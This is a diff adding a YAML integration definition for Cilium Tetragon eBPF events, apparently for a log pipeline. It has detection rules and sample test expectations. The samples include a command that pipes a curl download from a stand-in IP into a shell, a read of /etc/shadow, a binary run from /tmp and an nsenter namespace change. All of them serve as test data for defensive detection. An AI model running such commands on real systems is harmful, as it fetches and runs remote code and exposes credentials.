@@ -1,0 +1,30 @@
+id: tetragon
+name: Tetragon (eBPF)
+version: 1.0.0
+description: >
+  Cilium Tetragon's JSON export (export-filename, one event per line):
+  process executions, exits and kernel probe events, with the pod and
+  container each came from. config/logforge-tracing-policy.yaml adds probes
+  for reads of credential files and outbound connections. Rules for programs
+  run from writable directories in pods, downloads piped into a shell,
+  credential files read by unexpected programs, and namespace changes
+  (container escape).
+sources:
+  - name: Tetragon export
+    service: tetragon
+    paths: [/var/run/cilium/tetragon/tetragon.log]
+samples:
+  - file: samples/events.jsonl
+    service: tetragon
+    pipeline: tetragon-events
+    expect:
+      - contains: exec /tmp/x
+        fields: {host: node-3, attrs.event_type: process_exec, attrs.binary: /tmp/x, attrs.k8s_namespace: payments,
+                 attrs.k8s_pod: api-7d9f, attrs.container_image: ghcr.io/acme/api:1.2, attrs.ocsf.class_uid: 1007}
+      - contains: curl
+        fields: {attrs.parent_binary: /bin/sh, attrs.arguments: "-c curl -s http://203.0.113.7/x.sh | sh"}
+      - fields: {attrs.event_type: process_kprobe, attrs.function: security_file_permission, attrs.file_path: /etc/shadow,
+                 attrs.ocsf.class_uid: 1001}
+      - fields: {attrs.binary: /usr/bin/nsenter}
+    rules: [tetragon-exec-from-writable-dir, tetragon-download-piped-to-shell, tetragon-credential-file-read,
+            tetragon-namespace-change]
